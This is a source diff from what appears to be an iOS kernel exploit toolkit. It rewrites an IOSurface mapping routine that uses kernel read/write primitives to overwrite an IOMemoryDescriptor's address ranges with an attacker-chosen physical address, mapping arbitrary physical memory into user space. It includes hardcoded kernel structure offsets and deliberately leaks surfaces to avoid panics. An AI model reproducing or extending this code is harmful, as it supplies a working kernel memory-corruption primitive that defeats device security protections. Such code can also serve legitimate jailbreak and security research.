@@ -309,114 +309,107 @@ static uint64_t iosurf_safe_read64(void *addr, bool *ok)
 	return value;
 }
 
-int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32_t cacheMode)
+static mach_port_t IOSurface_map_getSurfacePortSized(uint64_t size, uint32_t cacheMode)
 {
-	void *lastMapped = NULL;
-	for (int strategy = 0; strategy < 6; strategy++) {
-		uint64_t magic = 0x4D4150494E470000ULL | (uint64_t)(strategy + 1);
-		BOOL noPremap = (strategy == 4 || strategy == 5);
-		mach_port_t surfaceMachPort = noPremap ?
-			IOSurface_map_getSurfacePortNoPremap(magic, cacheMode) :
-			IOSurface_map_getSurfacePort(magic, cacheMode);
-		uint64_t surfaceSendRight = IOSurface_port_getSendRight(surfaceMachPort);
-		uint64_t surface = IOSurfaceSendRight_get_surface(surfaceSendRight);
-		uint64_t desc = IOSurface_get_memoryDescriptor(surface);
-		uint64_t ranges = IOMemoryDescriptor_get_ranges(desc);
-		BOOL minimal = (strategy == 0 || strategy == 2 || strategy == 4);
-		BOOL clearCache = (strategy == 2 || strategy == 3);
-		BOOL log = iosurf_debug_count < 96;
-		if (log) {
-			iosurf_debug_count++;
-			iosurf_dump_state("begin", pa, size, surface, desc, ranges);
-			if (pa == 0x206050000) {
-				uint64_t pva = phystokv(pa);
-				iosurf_log("[IOSURF]   phystokv(pa)=0x%llx val=0x%llx\n", pva,
-					iosurf_is_kaddr(pva) ? kread64(pva) : 0);
-			}
-		}
+	uint64_t allocSize = (size + 0xfffULL) & ~0xfffULL;
+	if (allocSize < 0x4000) allocSize = 0x4000;
 
-		uint64_t kallocRanges = 0;
-		if (strategy == 6) {
-			uint64_t kr = 0;
-			if (gPrimitives.kalloc_global && gPrimitives.kalloc_global(&kr, 0x10) == 0) {
-				kwrite64(kr, pa);
-				kwrite64(kr + 8, size);
-				kallocRanges = kr;
-				IOMemoryDescriptor_set_ranges(desc, kr);
-			}
-			if (log) iosurf_log("[IOSURF] s%d kalloc=0x%llx\n", strategy, kr);
-		} else {
-			// Patch the descriptor's ranges array in place.
-			if (iosurf_is_kaddr(ranges)) {
-				iosurf_write64(ranges, pa, "ranges.pa");
-				iosurf_write64(ranges + 8, size, "ranges.size");
-			}
-			if (log) iosurf_log("[IOSURF] s%d inplace ranges=0x%llx\n", strategy, ranges);
-		}
-
-		iosurf_write64(desc + 0x50, size, "desc.size");
-		if (!minimal) {
-			iosurf_write64(desc + 0x70, 0, "desc.70");
-			iosurf_write64(desc + 0x18, 0, "desc.18");
-			iosurf_write64(desc + 0x90, 0, "desc.90");
-			iosurf_write8(desc + 0x88, 1, "desc.wired");
-			uint32_t flags = IOMemoryDescriptor_get_flags(desc);
-			iosurf_write32(desc + 0x20, (flags & ~0x410) | 0x20, "desc.flags");
-			iosurf_write64(desc + 0x28, 0, "desc.memref");
-		}
-		if (clearCache) {
-			iosurf_write64(surface + 0x150, 0, "surf.150");
-			iosurf_write64(surface + 0x170, 0, "surf.170");
-		}
-
-		if (log) {
-			iosurf_log("[IOSURF] after patch desc+18=0x%llx desc+50=0x%llx desc+60=0x%llx desc+28=0x%llx desc+70=0x%llx desc+90=0x%llx surf+150=0x%llx\n",
-				kread64(desc + 0x18), kread64(desc + 0x50), kread64(desc + 0x60), kread64(desc + 0x28),
-				kread64(desc + 0x70), kread64(desc + 0x90), kread64(surface + 0x150));
-			if (iosurf_is_kaddr(ranges)) {
-				iosurf_log("[IOSURF] ranges now 0x%llx 0x%llx\n", kread64(ranges), kread64(ranges + 8));
-			}
-			if (kallocRanges) {
-				iosurf_log("[IOSURF] kalloc now 0x%llx 0x%llx\n", kread64(kallocRanges), kread64(kallocRanges + 8));
-			}
-		}
-
-		IOSurfaceRef mappedSurfaceRef = IOSurfaceLookupFromMachPort(surfaceMachPort);
-		void *mapped = mappedSurfaceRef ? IOSurfaceGetBaseAddress(mappedSurfaceRef) : NULL;
-		bool readOK = false;
-		uint64_t first = mapped ? iosurf_safe_read64(mapped, &readOK) : 0;
-		BOOL strategyOK = NO;
-		if (mapped && readOK) {
-			if (!noPremap) {
-				strategyOK = (first != magic);
-			} else if (pa == 0x206050000) {
-				strategyOK = (first != 0);
-			} else {
-				uint64_t kva = phystokv(pa);
-				if (kva) {
-					strategyOK = (first == kread64(kva));
-				} else {
-					strategyOK = (first != 0);
-				}
-			}
-		}
-		if (log) {
-			iosurf_log("[IOSURF] s%d mapped=%p readOK=%d first=0x%llx magic=0x%llx ok=%d\n",
-				strategy, mapped, readOK, first, magic, strategyOK);
-		}
-		lastMapped = mapped;
-		if (strategyOK) {
-			iosurf_log("[IOSURF] SUCCESS strategy=%d pa=0x%llx size=0x%llx first=0x%llx\n", strategy, pa, size, first);
-			*uaddr = mapped;
-			return 0;
-		}
-		// Leak failed attempts: releasing a surface whose descriptor we patched
-		// makes iOS 27 free our fake ranges pointer and panic.
+	void *userPage = NULL;
+	kern_return_t kr = vm_allocate(mach_task_self(), (vm_address_t *)&userPage, allocSize, VM_FLAGS_ANYWHERE);
+	if (kr != KERN_SUCCESS || userPage == NULL) {
+		iosurf_log("[IOSURF] vm_allocate size=0x%llx failed kr=0x%x\n", allocSize, kr);
+		return MACH_PORT_NULL;
 	}
 
-	iosurf_log("[IOSURF] ALL STRATEGIES FAILED pa=0x%llx size=0x%llx\n", pa, size);
-	*uaddr = lastMapped;
-	return 0;
+	uint64_t addrRanges[2] = {(uint64_t)userPage, allocSize};
+	NSData *rangesData = [NSData dataWithBytes:addrRanges length:sizeof(addrRanges)];
+	NSMutableDictionary *props = [@{
+		(__bridge NSString *)kIOSurfaceWidth : @120,
+		(__bridge NSString *)kIOSurfaceHeight : @120,
+		(__bridge NSString *)kIOSurfaceBytesPerElement : @4,
+		@"IOSurfaceAllocSize" : @(allocSize),
+		@"IOSurfaceAddressRanges" : rangesData,
+	} mutableCopy];
+	if (cacheMode != 0) {
+		props[(__bridge NSString *)kIOSurfaceCacheMode] = @(cacheMode);
+	}
+	IOSurfaceRef surfaceRef = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+	if (!surfaceRef) {
+		iosurf_log("[IOSURF] IOSurfaceCreate size=0x%llx failed\n", allocSize);
+		return MACH_PORT_NULL;
+	}
+	mach_port_t port = IOSurfaceCreateMachPort(surfaceRef);
+	IOSurfaceDecrementUseCount(surfaceRef);
+	CFRelease(surfaceRef);
+	iosurf_log("[IOSURF] created port=0x%x alloc=0x%llx userPage=%p\n", port, allocSize, userPage);
+	return port;
+}
+
+int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32_t cacheMode)
+{
+	if (!uaddr) return -1;
+	*uaddr = NULL;
+	if (pa == 0 || size == 0) {
+		iosurf_log("[IOSURF] invalid range pa=0x%llx size=0x%llx\n", pa, size);
+		return -1;
+	}
+	if (gPrimitives.kwrite_fake_ranges == NULL) {
+		iosurf_log("[IOSURF] no fake ranges primitive\n");
+		return -1;
+	}
+
+	mach_port_t surfaceMachPort = IOSurface_map_getSurfacePortSized(size, cacheMode);
+	if (surfaceMachPort == MACH_PORT_NULL) {
+		iosurf_log("[IOSURF] surface creation failed pa=0x%llx size=0x%llx\n", pa, size);
+		return -1;
+	}
+	uint64_t surfaceSendRight = IOSurface_port_getSendRight(surfaceMachPort);
+	uint64_t surface = IOSurfaceSendRight_get_surface(surfaceSendRight);
+	uint64_t desc = IOSurface_get_memoryDescriptor(surface);
+	uint64_t ranges = IOMemoryDescriptor_get_ranges(desc);
+	BOOL log = iosurf_debug_count < 96;
+	if (log) {
+		iosurf_debug_count++;
+		iosurf_dump_state("begin", pa, size, surface, desc, ranges);
+	}
+
+	int writeRC = -1;
+	if (iosurf_is_kaddr(desc)) {
+		writeRC = gPrimitives.kwrite_fake_ranges(desc + 0x60, pa, size);
+	}
+	uint64_t patchedRanges = iosurf_is_kaddr(desc) ? kread64(desc + 0x60) : 0;
+	iosurf_log("[IOSURF] fake_ranges rc=%d desc=0x%llx desc+50=0x%llx old_ranges=0x%llx new_ranges=0x%llx",
+		writeRC, desc, iosurf_is_kaddr(desc) ? kread64(desc + 0x50) : 0, ranges, patchedRanges);
+	if (iosurf_is_kaddr(patchedRanges)) {
+		iosurf_log(" fake={0x%llx,0x%llx}\n",
+			kread64(patchedRanges), kread64(patchedRanges + 8));
+	} else {
+		iosurf_log("\n");
+	}
+	if (writeRC != 0) {
+		iosurf_log("[IOSURF] FAKE_RANGES_FAILED rc=%d pa=0x%llx size=0x%llx\n", writeRC, pa, size);
+		return -1;
+	}
+
+	IOSurfaceRef mappedSurfaceRef = IOSurfaceLookupFromMachPort(surfaceMachPort);
+	void *mapped = mappedSurfaceRef ? IOSurfaceGetBaseAddress(mappedSurfaceRef) : NULL;
+	bool readOK = false;
+	uint64_t first = mapped ? iosurf_safe_read64(mapped, &readOK) : 0;
+	iosurf_log("[IOSURF] mapped=%p readOK=%d first=0x%llx surface+48=0x%llx surface+50=0x%llx surface+150=0x%llx surface+170=0x%llx\n",
+		mapped, readOK, first,
+		iosurf_is_kaddr(surface) ? kread64(surface + 0x48) : 0,
+		iosurf_is_kaddr(surface) ? kread64(surface + 0x50) : 0,
+		iosurf_is_kaddr(surface) ? kread64(surface + 0x150) : 0,
+		iosurf_is_kaddr(surface) ? kread64(surface + 0x170) : 0);
+	if (mapped) {
+		*uaddr = mapped;
+		iosurf_log("[IOSURF] SUCCESS pa=0x%llx size=0x%llx mapped=%p first=0x%llx\n", pa, size, mapped, first);
+		return 0;
+	}
+	// Leak the patched surface: releasing it would free our kernel-scratch
+	// fake ranges pointer and panic.
+	iosurf_log("[IOSURF] MAP_FAILED pa=0x%llx size=0x%llx\n", pa, size);
+	return -1;
 }
 
 int IOSurface_map(uint64_t pa, uint64_t size, void **uaddr) {
